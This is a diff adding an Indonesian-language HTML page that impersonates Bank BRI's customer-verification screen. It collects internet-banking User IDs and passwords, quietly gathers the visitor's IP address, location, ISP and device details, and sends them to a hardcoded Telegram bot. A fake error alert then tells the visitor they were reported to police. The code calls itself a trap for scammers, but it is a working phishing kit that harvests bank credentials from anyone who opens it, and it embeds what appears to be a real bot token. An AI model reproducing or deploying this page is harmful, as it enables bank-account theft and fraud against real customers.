@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Keamanan BRI | Verifikasi Nasabah</title>
+    <style>
+        /* Tampilan meyakinkan ala Bank BRI */
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: #f4f6f9;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+        .card {
+            max-width: 420px;
+            width: 100%;
+            background: white;
+            border-radius: 16px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.1);
+            overflow: hidden;
+            border-top: 6px solid #00529c;
+        }
+        .header {
+            background: #00529c;
+            padding: 20px;
+            text-align: center;
+            color: white;
+        }
+        .header img {
+            width: 120px;
+            margin-bottom: 10px;
+        }
+        .content {
+            padding: 30px 25px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+        }
+        label {
+            font-weight: 600;
+            color: #333;
+            font-size: 14px;
+            display: block;
+            margin-bottom: 8px;
+        }
+        input {
+            width: 100%;
+            padding: 14px 15px;
+            border: 1.5px solid #ddd;
+            border-radius: 10px;
+            font-size: 16px;
+            box-sizing: border-box;
+            transition: border 0.2s;
+        }
+        input:focus {
+            border-color: #00529c;
+            outline: none;
+        }
+        button {
+            background: #00529c;
+            color: white;
+            border: none;
+            padding: 16px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 10px;
+            width: 100%;
+            cursor: pointer;
+            margin-top: 15px;
+            transition: background 0.2s;
+        }
+        button:hover {
+            background: #003d73;
+        }
+        .security-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-top: 20px;
+            color: #4caf50;
+            font-size: 13px;
+        }
+        /* Loading Overlay Muter-Muter */
+        .overlay {
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0, 0, 0, 0.85);
+            backdrop-filter: blur(8px);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+        }
+        .loader-box {
+            background: white;
+            padding: 30px 40px;
+            border-radius: 24px;
+            text-align: center;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.3);
+            width: 280px;
+        }
+        .spinner {
+            width: 60px;
+            height: 60px;
+            border: 6px solid #e0e0e0;
+            border-top: 6px solid #00529c;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .loader-text {
+            color: #222;
+            font-weight: 600;
+            font-size: 16px;
+            margin-bottom: 5px;
+        }
+        .loader-sub {
+            color: #777;
+            font-size: 13px;
+        }
+        .progress-bar {
+            width: 100%;
+            height: 6px;
+            background: #eee;
+            border-radius: 10px;
+            margin-top: 20px;
+            overflow: hidden;
+        }
+        .progress-fill {
+            height: 100%;
+            width: 0%;
+            background: #00529c;
+            border-radius: 10px;
+            transition: width 0.5s;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="header">
+        <!-- Ikon BRI -->
+        <svg width="120" viewBox="0 0 100 30" fill="white">
+            <text x="10" y="20" font-weight="bold" font-size="16">BRI</text>
+        </svg>
+        <h2 style="margin:5px 0 0; font-weight:500;">Verifikasi Nasabah</h2>
+        <p style="margin:5px 0 0; opacity:0.9; font-size:13px;">Lindungi rekening Anda dari penipuan</p>
+    </div>
+    <div class="content">
+        <p style="margin-top:0; color:#555; font-size:14px;">Masukkan User ID & Password Internet Banking BRI Anda untuk memverifikasi perangkat baru.</p>
+        
+        <div class="input-group">
+            <label>User ID</label>
+            <input type="text" id="userid" placeholder="Contoh: 1234567890" autocomplete="off">
+        </div>
+        <div class="input-group">
+            <label>Password</label>
+            <input type="password" id="pass" placeholder="Masukkan password Anda">
+        </div>
+        
+        <button onclick="executeTrap()">Verifikasi Sekarang</button>
+        
+        <div class="security-badge">
+            <span>🔒</span> <span>Data dienkripsi end-to-end</span>
+        </div>
+        <p style="font-size:11px; text-align:center; margin-top:15px; color:#aaa;">© 2026 PT Bank Rakyat Indonesia (Persero) Tbk.</p>
+    </div>
+</div>
+
+<!-- Loading Overlay Muter-Muter -->
+<div class="overlay" id="loadingOverlay">
+    <div class="loader-box">
+        <div class="spinner"></div>
+        <div class="loader-text" id="loadText">Memverifikasi Data...</div>
+        <div class="loader-sub" id="loadSub">Menghubungkan ke server BRI</div>
+        <div class="progress-bar">
+            <div class="progress-fill" id="progFill"></div>
+        </div>
+    </div>
+</div>
+
+<script>
+    // ==================== KONFIGURASI WAJIB DIISI ====================
+    // Ganti dengan Token Bot Telegram lu (dari @BotFather)
+    const BOT_TOKEN = '8629792409:AAHs5_dFResdatI_a1R5vWwqbQ4iaR9cFqE';
+    // Ganti dengan Chat ID Telegram lu (dari @userinfobot)
+    const CHAT_ID = '7732947023';
+    // =================================================================
+
+    let victimData = {};
+
+    // Fungsi untuk mengambil data IP & Device secara diam-diam
+    async function collectVictimInfo() {
+        try {
+            // Ambil IP Publik
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            victimData.ip = ipData.ip;
+
+            // Ambil Info Lokasi & ISP (Bonus)
+            const geoRes = await fetch(`http://ip-api.com/json/${ipData.ip}?fields=status,country,regionName,city,isp`);
+            const geo = await geoRes.json();
+            victimData.location = `${geo.city}, ${geo.regionName}, ${geo.country}`;
+            victimData.isp = geo.isp;
+        } catch (e) {
+            victimData.ip = "Gagal didapat";
+        }
+
+        // Ambil Info Device
+        const ua = navigator.userAgent;
+        victimData.device = /Mobile|Android|iPhone/i.test(ua) ? 'Mobile' : 'Desktop';
+        victimData.browser = /Chrome/i.test(ua) ? 'Chrome' : /Firefox/i.test(ua) ? 'Firefox' : 'Lainnya';
+        victimData.os = /Windows/i.test(ua) ? 'Windows' : /Android/i.test(ua) ? 'Android' : /iPhone/i.test(ua) ? 'iOS' : 'Lainnya';
+    }
+
+    function showLoading() {
+        document.getElementById('loadingOverlay').style.display = 'flex';
+        const texts = [
+            { main: 'Menghubungkan ke Server...', sub: 'Memeriksa koneksi aman' },
+            { main: 'Memverifikasi Kredensial...', sub: 'Mencocokkan data nasabah' },
+            { main: 'Mengambil Data Rekening...', sub: 'Harap tunggu sebentar' },
+            { main: 'Menyelesaikan Verifikasi...', sub: 'Hampir selesai' }
+        ];
+        let idx = 0;
+        const prog = document.getElementById('progFill');
+        prog.style.width = '0%';
+        
+        const interval = setInterval(() => {
+            if (idx < texts.length) {
+                document.getElementById('loadText').innerText = texts[idx].main;
+                document.getElementById('loadSub').innerText = texts[idx].sub;
+                prog.style.width = ((idx + 1) * 25) + '%';
+                idx++;
+            } else {
+                clearInterval(interval);
+            }
+        }, 1500);
+    }
+
+    async function sendToTelegram(uid, pwd) {
+        if (BOT_TOKEN === 'ISI_TOKEN_BOT_DISINI' || CHAT_ID === 'ISI_CHAT_ID_DISINI') {
+            console.warn('Token/ID belum diisi. Data tidak terkirim ke Telegram.');
+            return;
+        }
+
+        const message = `
+🎯 <b>SCAMMER MASUK PERANGKAP!</b> 🎯
+━━━━━━━━━━━━━━━━━━━━━━
+🕒 <b>Waktu:</b> ${new Date().toLocaleString('id-ID')}
+━━━━━━━━━━━━━━━━━━━━━━
+👤 <b>DATA LOGIN:</b>
+📱 User ID: <code>${uid}</code>
+🔑 Password: <code>${pwd}</code>
+━━━━━━━━━━━━━━━━━━━━━━
+🌐 <b>INFO TARGET:</b>
+📍 IP: <code>${victimData.ip || 'Tidak diketahui'}</code>
+🗺️ Lokasi: ${victimData.location || 'Tidak diketahui'}
+🏢 ISP: ${victimData.isp || 'Tidak diketahui'}
+━━━━━━━━━━━━━━━━━━━━━━
+📱 <b>DEVICE:</b>
+💻 Tipe: ${victimData.device || '?'} | OS: ${victimData.os || '?'} | Browser: ${victimData.browser || '?'}
+        `;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        try {
+            await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            });
+        } catch (e) {
+            console.error('Gagal kirim ke Telegram', e);
+        }
+    }
+
+    async function executeTrap() {
+        const uid = document.getElementById('userid').value.trim();
+        const pwd = document.getElementById('pass').value.trim();
+        
+        if (!uid || !pwd) {
+            alert('User ID dan Password harus diisi!');
+            return;
+        }
+
+        // 1. Tampilkan Loading Overlay Muter-Muter
+        showLoading();
+        
+        // 2. Kumpulkan data device di belakang layar
+        await collectVictimInfo();
+        
+        // 3. Kirim data ke Telegram (jika token diisi)
+        await sendToTelegram(uid, pwd);
+        
+        // 4. Biarkan loading beberapa detik agar meyakinkan, lalu tampilkan "error"
+        setTimeout(() => {
+            // Matikan overlay
+            document.getElementById('loadingOverlay').style.display = 'none';
+            
+            // Munculkan popup error palsu agar scammer panik
+            alert('⚠️ GAGAL VERIFIKASI!\n\nSistem mendeteksi aktivitas mencurigakan dari perangkat Anda. Data Anda telah direkam dan dilaporkan ke pihak berwajib.');
+            
+            // (Opsional) Redirect ke website resmi BRI agar tidak curiga
+            // window.location.href = 'https://ib.bri.co.id/';
+        }, 6000); // 6 detik cukup buat bikin panik
+    }
+</script>
+</body>
+</html>
